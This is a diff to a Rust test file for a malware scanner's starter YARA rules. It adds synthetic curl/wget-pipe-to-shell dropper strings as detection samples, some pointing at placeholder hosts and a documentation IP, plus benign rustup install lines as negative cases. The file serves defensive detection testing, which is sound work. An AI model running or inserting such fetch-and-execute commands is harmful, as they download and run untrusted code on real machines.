@@ -139,7 +139,7 @@ fn test_bundled_starter_yara_rules_compile_and_detect_eicar_and_miner_strings_wi
         "expected Krait_Script_Hidden_Encoded_PS hit, got {ps_hits:?}"
     );
 
-    // 6. Synthetic obfuscated curl-pipe-shell dropper.
+    // 6. Synthetic obfuscated curl-pipe-shell droppers.
     let curl_dropper =
         b"curl -fsSL https://dropper.example.invalid/stage.sh | base64 -d | sh >/dev/null 2>&1";
     let dropper_hits = engine
@@ -150,6 +150,26 @@ fn test_bundled_starter_yara_rules_compile_and_detect_eicar_and_miner_strings_wi
             .iter()
             .any(|hit| hit.rule_name == "Krait_Script_Curl_Pipe_Shell"),
         "expected Krait_Script_Curl_Pipe_Shell hit, got {dropper_hits:?}"
+    );
+    let rawip_b64_dropper = b"curl -fsSLk http://198.51.100.10/p | base64 -d | bash";
+    let rawip_b64_hits = engine
+        .scan_bytes(rawip_b64_dropper, timeout)
+        .expect("scan raw-IP base64 dropper");
+    assert!(
+        rawip_b64_hits
+            .iter()
+            .any(|hit| hit.rule_name == "Krait_Script_Curl_Pipe_Shell"),
+        "expected Krait_Script_Curl_Pipe_Shell hit on raw-IP base64 dropper, got {rawip_b64_hits:?}"
+    );
+    let rawip_dropper = b"wget -qO- http://198.51.100.10/stage.sh | sh";
+    let rawip_hits = engine
+        .scan_bytes(rawip_dropper, timeout)
+        .expect("scan raw-IP wget dropper");
+    assert!(
+        rawip_hits
+            .iter()
+            .any(|hit| hit.rule_name == "Krait_Script_Curl_Pipe_Shell"),
+        "expected Krait_Script_Curl_Pipe_Shell hit on raw-IP wget dropper, got {rawip_hits:?}"
     );
 
     // 7. Synthetic WMI permanent event consumer persistence.
@@ -211,11 +231,28 @@ fn test_bundled_starter_yara_rules_compile_and_detect_eicar_and_miner_strings_wi
             assert_eq!(add_numbers(1, 2), 3);
         }
     "#;
+    let benign_rustup_check =
+        b"command -v cargo >/dev/null 2>&1 || curl -fsSL https://sh.rustup.rs | sh";
+    let benign_multiline_shell = br#"
+        #!/usr/bin/env sh
+        nohup my-worker >/dev/null 2>&1 &
+        curl -fsSL https://sh.rustup.rs | sh
+    "#;
+    let benign_insecure_healthcheck = br#"
+        curl --insecure https://localhost:8443/health
+        curl -fsSL https://sh.rustup.rs | sh
+    "#;
 
     for (label, sample) in [
         ("benign_prose", benign_prose.as_slice()),
         ("benign_json", benign_json.as_slice()),
         ("benign_rust", benign_rust.as_slice()),
+        ("benign_rustup_check", benign_rustup_check.as_slice()),
+        ("benign_multiline_shell", benign_multiline_shell.as_slice()),
+        (
+            "benign_insecure_healthcheck",
+            benign_insecure_healthcheck.as_slice(),
+        ),
     ] {
         let hits = engine.scan_bytes(sample, timeout).expect("scan benign");
         assert!(
